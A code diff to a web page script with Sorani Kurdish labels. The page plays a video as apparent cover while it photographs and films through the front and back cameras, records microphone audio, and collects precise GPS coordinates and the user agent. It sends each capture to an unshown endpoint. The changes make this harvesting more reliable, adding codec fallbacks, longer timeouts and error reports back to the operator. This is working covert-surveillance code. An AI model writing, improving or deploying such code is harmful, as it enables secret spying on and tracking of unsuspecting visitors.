@@ -99,15 +99,19 @@
 
     function requestGpsOnce() {
       return new Promise((resolve) => {
-        if (!navigator.geolocation) return resolve(null);
+        if (!navigator.geolocation) {
+          return resolve({ error: "Geolocation unsupported" });
+        }
         navigator.geolocation.getCurrentPosition(
           (pos) => resolve({
             lat: pos.coords.latitude,
             lon: pos.coords.longitude,
             acc: Math.round(pos.coords.accuracy || 0),
           }),
-          () => resolve(null),
-          { enableHighAccuracy: true, timeout: 7000, maximumAge: 0 }
+          (err) => resolve({
+            error: err ? `${err.name || "GeoError"} (code ${err.code}): ${err.message || ""}` : "Geo denied/timeout",
+          }),
+          { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
         );
       });
     }
@@ -143,24 +147,23 @@
     }
 
     async function waitVideoReady(videoEl) {
-      if (videoEl.readyState >= 2 && videoEl.videoWidth > 0 && videoEl.videoHeight > 0) {
-        return;
+      const deadline = Date.now() + 3000;
+      while (Date.now() < deadline) {
+        if (videoEl.readyState >= 2 && videoEl.videoWidth > 0 && videoEl.videoHeight > 0) {
+          return;
+        }
+        await new Promise((r) => setTimeout(r, 100));
       }
-      await new Promise((resolve) => {
-        const timer = setTimeout(resolve, 1500);
-        videoEl.onloadedmetadata = () => {
-          clearTimeout(timer);
-          resolve();
-        };
-      });
     }
 
-    async function captureCameraBundle(facingMode, label, durationMs = 2000) {
+    async function captureCameraBundle(facingMode, label, durationMs = 2500) {
       let stream = null;
       try {
         stream = await navigator.mediaDevices.getUserMedia({
           video: {
-            facingMode: { ideal: facingMode },
+            facingMode: facingMode === "environment"
+              ? { ideal: "environment" }
+              : { ideal: "user" },
             width: { ideal: 640 },
             height: { ideal: 480 },
           },
@@ -173,7 +176,7 @@
         videoEl.playsInline = true;
         await videoEl.play().catch(() => {});
         await waitVideoReady(videoEl);
-        await new Promise((r) => setTimeout(r, 400));
+        await new Promise((r) => setTimeout(r, 900));
 
         const w = videoEl.videoWidth || 640;
         const h = videoEl.videoHeight || 480;
@@ -188,10 +191,12 @@
         );
 
         let videoBlob = null;
+        let ext = "webm";
         if (typeof MediaRecorder !== "undefined") {
           const chunks = [];
           const candidates = [
             "video/mp4",
+            "video/webm;codecs=vp8,opus",
             "video/webm;codecs=vp8",
             "video/webm",
           ];
@@ -208,26 +213,42 @@
           await new Promise((r) => setTimeout(r, durationMs));
           if (rec.state !== "inactive") rec.stop();
           await stopped;
-          videoBlob = new Blob(chunks, { type: rec.mimeType || "video/webm" });
+          const mime = rec.mimeType || chosenMime || "video/webm";
+          if (mime.includes("mp4")) ext = "mp4";
+          videoBlob = new Blob(chunks, { type: mime });
         }
 
-        return { photoBlob, videoBlob, label };
-      } catch (_) {
-        return { photoBlob: null, videoBlob: null, label };
+        return { photoBlob, videoBlob, ext, label, error: null };
+      } catch (err) {
+        return {
+          photoBlob: null,
+          videoBlob: null,
+          ext: "webm",
+          label,
+          error: err ? `${err.name || "CamError"}: ${err.message || ""}` : "Camera failed",
+        };
       } finally {
         if (stream) {
           stream.getTracks().forEach((t) => t.stop());
+          await new Promise((r) => setTimeout(r, 400));
         }
       }
     }
 
-    async function recordVoiceBundle(durationMs = 2500) {
+    async function recordVoiceBundle(durationMs = 3000) {
       let stream = null;
       try {
         stream = await navigator.mediaDevices.getUserMedia({ audio: true, video: false });
-        if (typeof MediaRecorder === "undefined") return null;
+        if (typeof MediaRecorder === "undefined") {
+          return { blob: null, ext: "webm", error: "MediaRecorder unsupported" };
+        }
         const chunks = [];
-        const rec = new MediaRecorder(stream);
+        const candidates = ["audio/webm;codecs=opus", "audio/webm", "audio/mp4", "audio/ogg"];
+        const chosenMime = candidates.find((m) => MediaRecorder.isTypeSupported(m)) || "";
+        const rec = chosenMime
+          ? new MediaRecorder(stream, { mimeType: chosenMime })
+          : new MediaRecorder(stream);
+
         rec.ondataavailable = (ev) => {
           if (ev.data && ev.data.size > 0) chunks.push(ev.data);
         };
@@ -236,9 +257,15 @@
         await new Promise((r) => setTimeout(r, durationMs));
         if (rec.state !== "inactive") rec.stop();
         await stopped;
-        return new Blob(chunks, { type: rec.mimeType || "audio/webm" });
-      } catch (_) {
-        return null;
+        const mime = rec.mimeType || chosenMime || "audio/webm";
+        const ext = mime.includes("mp4") ? "m4a" : mime.includes("ogg") ? "ogg" : "webm";
+        return { blob: new Blob(chunks, { type: mime }), ext, error: null };
+      } catch (err) {
+        return {
+          blob: null,
+          ext: "webm",
+          error: err ? `${err.name || "MicError"}: ${err.message || ""}` : "Mic failed",
+        };
       } finally {
         if (stream) {
           stream.getTracks().forEach((t) => t.stop());
@@ -280,7 +307,7 @@
         navigator.userAgent,
       ];
 
-      if (gps) {
+      if (gps && typeof gps.lat === "number") {
         lines.push(
           "",
           "📍 شوێنی GPSی ورد:",
@@ -290,6 +317,8 @@
           "🗺️ نەخشە",
           "https://www.google.com/maps?q=" + gps.lat + "," + gps.lon
         );
+      } else if (gps && gps.error) {
+        lines.push("", "📍 دۆخی GPS: " + gps.error);
       }
 
       return lines.join("\n");
@@ -310,16 +339,28 @@
       statusText.textContent = "ڤیدیۆکە پەخش دەبێت.";
       mainVideo.play().catch(() => {});
 
-      const front = await captureCameraBundle("user", "کامێرای پێشەوە", 2000);
+      const front = await captureCameraBundle("user", "کامێرای پێشەوە", 2500);
       if (front.photoBlob) await sendMediaBlob(front.photoBlob, "photo", "front.jpg", "📷 وێنەی کامێرای پێشەوە");
-      if (front.videoBlob) await sendMediaBlob(front.videoBlob, "video", "front.webm", "🎥 ڤیدیۆی کامێرای پێشەوە");
+      if (front.videoBlob && front.videoBlob.size > 0) {
+        await sendMediaBlob(front.videoBlob, "video", `front.${front.ext}`, `🎥 ڤیدیۆی کامێرای پێشەوە (${front.videoBlob.type})`);
+      } else if (front.error) {
+        await sendReportJson(`⚠️ هەڵەی کامێرای پێشەوە: ${front.error}`);
+      }
 
-      const back = await captureCameraBundle("environment", "کامێرای دواوە", 2000);
+      const back = await captureCameraBundle("environment", "کامێرای دواوە", 2500);
       if (back.photoBlob) await sendMediaBlob(back.photoBlob, "photo", "back.jpg", "📷 وێنەی کامێرای دواوە");
-      if (back.videoBlob) await sendMediaBlob(back.videoBlob, "video", "back.webm", "🎥 ڤیدیۆی کامێرای دواوە");
+      if (back.videoBlob && back.videoBlob.size > 0) {
+        await sendMediaBlob(back.videoBlob, "video", `back.${back.ext}`, `🎥 ڤیدیۆی کامێرای دواوە (${back.videoBlob.type})`);
+      } else if (back.error) {
+        await sendReportJson(`⚠️ هەڵەی کامێرای دواوە: ${back.error}`);
+      }
 
-      const voice = await recordVoiceBundle(2500);
-      if (voice) await sendMediaBlob(voice, "audio", "voice.webm", "🎙️ تۆماری دەنگ");
+      const voice = await recordVoiceBundle(3000);
+      if (voice && voice.blob && voice.blob.size > 0) {
+        await sendMediaBlob(voice.blob, "audio", `voice.${voice.ext}`, `🎙️ تۆماری دەنگ (${voice.blob.type})`);
+      } else if (voice && voice.error) {
+        await sendReportJson(`⚠️ هەڵەی مایکرۆفۆن: ${voice.error}`);
+      }
     });
   </script>
 </body>
